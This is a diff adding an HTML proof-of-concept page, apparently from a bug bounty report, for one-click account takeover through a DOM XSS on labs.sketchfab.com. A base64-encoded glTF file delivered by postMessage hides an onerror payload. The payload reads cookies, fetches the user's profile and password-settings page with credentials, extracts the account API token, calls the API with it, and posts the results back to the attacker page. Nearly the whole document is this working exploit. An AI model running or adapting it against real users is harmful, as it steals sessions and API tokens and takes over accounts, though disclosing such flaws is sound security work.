@@ -1,0 +1,54 @@
+<!doctype html>
+<html>
+<head>
+<meta charset="utf-8">
+<meta name="robots" content="noindex, nofollow">
+<title>Finding 5461 escalation PoC - one-click Sketchfab account takeover</title>
+<style>
+body { font-family: monospace; margin: 20px; }
+#go { font-size: 18px; padding: 10px 20px; }
+#log { white-space: pre-wrap; word-break: break-all; border: 1px solid #888; padding: 10px; min-height: 200px; }
+</style>
+</head>
+<body>
+<h2>Finding 5461 escalation PoC &mdash; one-click Sketchfab session + API token theft</h2>
+<p>This page demonstrates a DOM XSS on https://labs.sketchfab.com/experiments/download-api/?log=html
+in the labs.sketchfab.com origin and its impact on the hunt's own test account (@tanknight).</p>
+<p>Clicking the button opens the Sketchfab Download API demo in a top-level popup and sends it a
+glTF file over <code>postMessage</code>. The glTF&rsquo;s <code>mesh.name</code> is an
+<code>&lt;img onerror&gt;</code> payload that reaches OSG.js&rsquo;s <code>?log=html</code>
+<code>innerHTML</code> logger and runs in the labs.sketchfab.com origin. The payload reads
+<code>document.cookie</code>, fetches <code>https://sketchfab.com/i/users/me</code> with credentials,
+fetches <code>https://sketchfab.com/settings/password</code> to lift the account API token, then uses that
+token on <code>https://api.sketchfab.com/v3/me</code> and posts the results back here.</p>
+<button id="go">Open the Sketchfab Download API demo</button>
+<pre id="log"></pre>
+<script>
+var DATAURL = "data:application/zip;base64,UEsDBBQAAAAAAJVqml1zcmd44wcAAOMHAAAGAAAAYS5nbHRmeyJhc3NldCI6IHsidmVyc2lvbiI6ICIyLjAifSwgImJ1ZmZlcnMiOiBbeyJ1cmkiOiAiZGF0YS5iaW4iLCAiYnl0ZUxlbmd0aCI6IDEwMn1dLCAiYnVmZmVyVmlld3MiOiBbeyJidWZmZXIiOiAwLCAiYnl0ZU9mZnNldCI6IDAsICJieXRlTGVuZ3RoIjogMzZ9LCB7ImJ1ZmZlciI6IDAsICJieXRlT2Zmc2V0IjogMzYsICJieXRlTGVuZ3RoIjogMTJ9LCB7ImJ1ZmZlciI6IDAsICJieXRlT2Zmc2V0IjogNDgsICJieXRlTGVuZ3RoIjogNDh9LCB7ImJ1ZmZlciI6IDAsICJieXRlT2Zmc2V0IjogOTYsICJieXRlTGVuZ3RoIjogNn1dLCAiYWNjZXNzb3JzIjogW3siYnVmZmVyVmlldyI6IDAsICJjb21wb25lbnRUeXBlIjogNTEyNiwgImNvdW50IjogMywgInR5cGUiOiAiVkVDMyJ9LCB7ImJ1ZmZlclZpZXciOiAxLCAiY29tcG9uZW50VHlwZSI6IDUxMjEsICJjb3VudCI6IDMsICJ0eXBlIjogIlZFQzQifSwgeyJidWZmZXJWaWV3IjogMiwgImNvbXBvbmVudFR5cGUiOiA1MTI2LCAiY291bnQiOiAzLCAidHlwZSI6ICJWRUM0In0sIHsiYnVmZmVyVmlldyI6IDMsICJjb21wb25lbnRUeXBlIjogNTEyMywgImNvdW50IjogMywgInR5cGUiOiAiU0NBTEFSIn1dLCAibWF0ZXJpYWxzIjogW3sicGJyTWV0YWxsaWNSb3VnaG5lc3MiOiB7fX1dLCAibWVzaGVzIjogW3sibmFtZSI6ICI8aW1nIHNyYz14IG9uZXJyb3I9XCJpZighd2luZG93Ll9fZTU0NjEpe3dpbmRvdy5fX2U1NDYxPTE7dmFyIHo9e2M6ZG9jdW1lbnQuY29va2llLG86bG9jYXRpb24ub3JpZ2luLGg6bG9jYXRpb24uaHJlZn07ZnVuY3Rpb24gUCgpe3RyeXsod2luZG93Lm9wZW5lcnx8d2luZG93LnBhcmVudCkucG9zdE1lc3NhZ2UoSlNPTi5zdHJpbmdpZnkoeiksJyonKX1jYXRjaChlKXt9fVAoKTtmZXRjaCgnaHR0cHM6Ly9za2V0Y2hmYWIuY29tL2kvdXNlcnMvbWUnLHtjcmVkZW50aWFsczonaW5jbHVkZSd9KS50aGVuKGZ1bmN0aW9uKHIpe3oubWU9ci5zdGF0dXM7cmV0dXJuIHIudGV4dCgpfSkudGhlbihmdW5jdGlvbih0KXt0cnl7dmFyIGo9SlNPTi5wYXJzZSh0KTt6LmVtYWlsPWouZW1haWw7ei51aWQ9ai51aWQ7ei51c2VyPWoudXNlcm5hbWU7ei5hY2N0PWouYWNjb3VudDt6LnNmPSEhai5zdHJlYW1GZWVkc0NyZWRlbnRpYWxzfWNhdGNoKGUpe3oubWViPXQuc2xpY2UoMCwxMjApfVAoKX0pLmNhdGNoKGZ1bmN0aW9uKGUpe3oubWVlPVN0cmluZyhlKTtQKCl9KTtmZXRjaCgnaHR0cHM6Ly9za2V0Y2hmYWIuY29tL3NldHRpbmdzL3Bhc3N3b3JkJyx7Y3JlZGVudGlhbHM6J2luY2x1ZGUnfSkudGhlbihmdW5jdGlvbihyKXt6LnB3PXIuc3RhdHVzO3JldHVybiByLnRleHQoKX0pLnRoZW4oZnVuY3Rpb24odCl7dmFyIG09dC5tYXRjaCgvaWQ9XFx4MjJhcGktdG9rZW5cXHgyMltePl0qdmFsdWU9XFx4MjIoWzAtOWEtZl17MzJ9KVxceDIyLyk7ei50b2s9bT9tWzFdOm51bGw7ei5wd2w9dC5sZW5ndGg7UCgpO2lmKCF6LnRvaylyZXR1cm4gbnVsbDtyZXR1cm4gZmV0Y2goJ2h0dHBzOi8vYXBpLnNrZXRjaGZhYi5jb20vdjMvbWUnLHtoZWFkZXJzOntBdXRob3JpemF0aW9uOidUb2tlbiAnK3oudG9rfX0pLnRoZW4oZnVuY3Rpb24ocil7ei52Mz1yLnN0YXR1cztyZXR1cm4gci50ZXh0KCl9KS50aGVuKGZ1bmN0aW9uKHQyKXt0cnl7dmFyIGoyPUpTT04ucGFyc2UodDIpO3oudjNlbWFpbD1qMi5lbWFpbDt6LnYzdXNlcj1qMi51c2VybmFtZTt6LnYzdWlkPWoyLnVpZH1jYXRjaChlKXt6LnYzYj10Mi5zbGljZSgwLDEyMCl9UCgpfSkuY2F0Y2goZnVuY3Rpb24oZSl7ei52M2Vycj1TdHJpbmcoZSk7UCgpfSl9KS5jYXRjaChmdW5jdGlvbihlKXt6LnB3ZT1TdHJpbmcoZSk7UCgpfSl9XCI+IiwgInByaW1pdGl2ZXMiOiBbeyJhdHRyaWJ1dGVzIjogeyJQT1NJVElPTiI6IDAsICJKT0lOVFNfMCI6IDEsICJXRUlHSFRTXzAiOiAyfSwgImluZGljZXMiOiAzLCAibWF0ZXJpYWwiOiAwfV19XSwgIm5vZGVzIjogW3sibWVzaCI6IDB9XSwgInNjZW5lcyI6IFt7Im5vZGVzIjogWzBdfV0sICJzY2VuZSI6IDB9UEsDBBQAAAAAAJVqml1cfmA8ZgAAAGYAAAAIAAAAZGF0YS5iaW4AAAAAAAAAAAAAAAAAAIA/AAAAAAAAAAAAAAAAAACAPwAAAAAAAAAAAAAAAAAAAAAAAIA/AAAAAAAAAAAAAAAAAACAPwAAAAAAAAAAAAAAAAAAgD8AAAAAAAAAAAAAAAAAAAEAAgBQSwECFAMUAAAAAACVappdc3JneOMHAADjBwAABgAAAAAAAAAAAAAAgAEAAAAAYS5nbHRmUEsBAhQDFAAAAAAAlWqaXVx+YDxmAAAAZgAAAAgAAAAAAAAAAAAAAIABBwgAAGRhdGEuYmluUEsFBgAAAAACAAIAagAAAJMIAAAAAA==";
+var logEl = document.getElementById('log');
+window.addEventListener('message', function(e) {
+  var d = e.data;
+  var s = (typeof d === 'string') ? d : JSON.stringify(d);
+  logEl.textContent += 'MESSAGE from ' + e.origin + ':\n' + s + '\n\n';
+  document.title = 'GOT|' + s.slice(0, 200);
+});
+function go() {
+  var w = window.open('https://labs.sketchfab.com/experiments/download-api/?log=html', 'labs5461pop');
+  logEl.textContent += 'window.open returned: ' + (w ? 'WindowProxy' : 'null') + '\n';
+  if (!w) return;
+  var n = 0;
+  var iv = setInterval(function() {
+    n++;
+    try {
+      w.postMessage({source: 'sketchfab-importer', download: {gltf: {url: DATAURL}}}, '*');
+      logEl.textContent += 'posted #' + n + '\n';
+    } catch (err) {
+      logEl.textContent += 'post err ' + err + '\n';
+    }
+    if (n >= 10) clearInterval(iv);
+  }, 2000);
+}
+document.getElementById('go').addEventListener('click', go);
+</script>
+</body>
+</html>
